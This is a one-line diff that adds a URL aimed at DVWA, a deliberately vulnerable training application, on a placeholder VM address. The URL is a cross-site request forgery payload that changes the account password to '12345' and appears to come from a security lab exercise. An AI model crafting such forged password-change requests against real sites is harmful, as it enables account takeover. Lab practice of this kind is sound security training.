@@ -1,0 +1,1 @@
+http://<IP_VM>/DVWA/vulnerabilities/csrf/?password_new=12345&password_conf=12345&Change=Change#
